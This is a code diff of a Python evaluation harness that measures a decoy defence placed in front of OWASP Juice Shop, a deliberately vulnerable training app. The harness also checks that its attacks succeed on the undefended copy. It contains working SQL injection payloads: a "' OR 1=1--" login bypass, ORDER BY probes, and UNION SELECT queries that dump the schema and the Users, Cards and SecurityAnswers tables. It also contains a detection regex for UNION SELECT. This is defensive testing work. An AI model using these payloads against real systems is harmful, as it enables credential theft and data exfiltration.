@@ -36,7 +36,7 @@ import httpx
 
 from adf.decoy.twin import private_values, public_text
 from tools.stats_report import wilson
-from tools.twin_stack import _docker, proxy_env, start_proxy, two_copies
+from tools.twin_stack import proxy_env, start_proxy, two_copies
 
 _AS_FROZEN = {"ADF_APPLICATION__LOGIN_PATH": ""}
 _NO_BAIT = {"ADF_BAIT__ENABLED": "false"}
@@ -49,6 +49,8 @@ ARMS = {
     "baited": {},
 }
 SEARCH = "/rest/products/search"
+#: What the search selects in the pinned version. With any other number a UNION only gives an error.
+COLUMNS = 10
 #: Demo accounts Juice Shop documents publicly. Attack and honest sessions use different
 #: ones, because a signed token for one account in one second is the same token.
 ATTACKER = ("jim@juice-sh.op", "ncc-1701", 2)
@@ -92,7 +94,7 @@ class Visitor:
 
 def _union(table: str, columns: str, rng: random.Random) -> str:
     end = rng.choice(["--", "-- ", "/*"])
-    cols = (columns.split(",") + [str(i) for i in range(1, 10)])[:9]
+    cols = (columns.split(",") + [str(i) for i in range(1, COLUMNS + 1)])[:COLUMNS]
     return f"{rng.choice(['zz', 'qwert', ''])}')) UNION SELECT {','.join(cols)} FROM {table}{end}"
 
 
@@ -195,12 +197,9 @@ def facts_of(folder: Path, plan) -> tuple[dict[str, str], dict[int, set[str]]]:
         conn.close()
 
 
-def injections_seen(container: str) -> int:
+def injections_seen(copy) -> int:
     """From the real application's own log, not from the proxy under test."""
-    with tempfile.TemporaryDirectory() as d:
-        _docker("cp", f"{container}:/juice-shop/logs", d)
-        text = "".join(f.read_text("utf-8", "replace") for f in Path(d).rglob("access.log*"))
-    return len(re.findall(r"UNION(?:%20|\+)SELECT", text, re.I))
+    return len(re.findall(r"UNION(?:%20|\+)SELECT", copy.access_log(), re.I))
 
 
 def _shape(value):
@@ -220,10 +219,11 @@ def parity(app_port: int) -> dict:
         token = v.post("/rest/user/login", json={"email": "' OR 1=1--", "password": "x"}).json()["authentication"]["token"]
         v.headers["Authorization"] = f"Bearer {token}"
         who.append(v)
-    payloads = ["", "apple", "'", "'))--", "')) ORDER BY 9--", "')) ORDER BY 10--", "')) UNION SELECT 1--",
-                "zz')) UNION SELECT sql,2,3,4,5,6,7,8,9 FROM sqlite_master--",
-                "zz')) UNION SELECT sqlite_version(),2,3,4,5,6,7,8,9--",
-                *(f"zz')) UNION SELECT id,2,3,4,5,6,7,8,9 FROM {t}--"
+    rest = ",".join(str(i) for i in range(2, COLUMNS + 1))
+    payloads = ["", "apple", "'", "'))--", f"')) ORDER BY {COLUMNS}--", f"')) ORDER BY {COLUMNS + 1}--",
+                "')) UNION SELECT 1--", f"zz')) UNION SELECT sql,{rest} FROM sqlite_master--",
+                f"zz')) UNION SELECT sqlite_version(),{rest}--",
+                *(f"zz')) UNION SELECT id,{rest} FROM {t}--"
                   for t in ("Users", "Cards", "Addresses", "SecurityAnswers", "Feedbacks", "nosuchtable"))]
     paths = [(SEARCH, {"q": q}) for q in payloads] + [(p, None) for p in (
         "/api/Users", "/api/Feedbacks", "/api/Complaints", "/api/Users/1", "/api/Users/99", "/rest/basket/1",
@@ -235,6 +235,8 @@ def parity(app_port: int) -> dict:
             r = v.get(path, params=params)
             body = _shape(r.json()) if "json" in r.headers.get("content-type", "") else None
             pair.append((r.status_code, r.headers.get("content-type"), sorted(r.headers), body))
+            if "UNION SELECT id" in str(params) and "nosuchtable" not in str(params) and r.status_code != 200:
+                raise RuntimeError(f"this injection does not work, so it compares nothing: {params}")
             ms[i].extend(v.get(path, params=params).elapsed.total_seconds() * 1000 for _ in range(5))
         answers.append((path, params, pair[0] == pair[1]))
     return {"requests": len(answers), "same_status_headers_and_structure": sum(a[2] for a in answers),
@@ -242,9 +244,9 @@ def parity(app_port: int) -> dict:
             "median_ms_real": round(statistics.median(ms[0]), 2), "median_ms_twin": round(statistics.median(ms[1]), 2)}
 
 
-def run_arm(arm: str, folder: Path, names, plan, sessions: int, seed: int, app_port: int, port: int) -> dict:
+def run_arm(arm: str, folder: Path, copies, plan, sessions: int, seed: int, app_port: int, port: int) -> dict:
     facts, own = facts_of(folder, plan)
-    rows, before_count = [], injections_seen(names[0])
+    rows, before_count = [], injections_seen(copies[0])
     with tempfile.TemporaryDirectory() as logs:
         env = proxy_env(folder, app_port, port, ADF_LOGGING__LOG_DIR=logs, ADF_LOGGING__LABEL_DIR=logs,
                         ADF_BAIT__HOLDOUT_FRACTION="0", **ARMS[arm])
@@ -286,7 +288,12 @@ def run_arm(arm: str, folder: Path, names, plan, sessions: int, seed: int, app_p
                 "statuses": [s["status"] for s in shown],
                 "decision_ms": shown[decided]["ms"] if decided is not None else None}
         del row["sid"]
-    return {"rows": rows, "injections_on_real_app": injections_seen(names[0]) - before_count}
+    if arm == "no_decoy":           # an attack that fails on the undefended site cannot show a defence
+        idle = {r["kind"] for r in rows if r["kind"] in ("union_dump", "one_shot", "login_bypass")
+                and not r["before"] + r["after"]}
+        if idle:
+            raise RuntimeError(f"these attacks take nothing from the real application: {sorted(idle)}")
+    return {"rows": rows, "injections_on_real_app": injections_seen(copies[0]) - before_count}
 
 
 def summarise(arm: dict) -> dict:
@@ -316,10 +323,10 @@ def main() -> None:
     ap.add_argument("--out", default="data/eval/twin_juiceshop_dev.json")
     args = ap.parse_args()
     started, result = time.time(), {"sessions_per_stream": args.sessions, "seed": args.seed, "arms": {}}
-    with tempfile.TemporaryDirectory() as d, two_copies(Path(d), args.port_base, name="adf-twineval") as (names, plan):
+    with tempfile.TemporaryDirectory() as d, two_copies(Path(d), args.port_base, name="adf-twineval") as (copies, plan):
         result["parity"] = parity(args.port_base)
         for i, arm in enumerate(ARMS):
-            done = run_arm(arm, Path(d), names, plan, args.sessions, args.seed, args.port_base, args.port_base + 10 + i)
+            done = run_arm(arm, Path(d), copies, plan, args.sessions, args.seed, args.port_base, args.port_base + 10 + i)
             result["arms"][arm] = {"summary": summarise(done), "sessions": done["rows"]}
     Path(args.out).parent.mkdir(parents=True, exist_ok=True)
     Path(args.out).write_text(json.dumps(result, indent=1), encoding="utf-8")
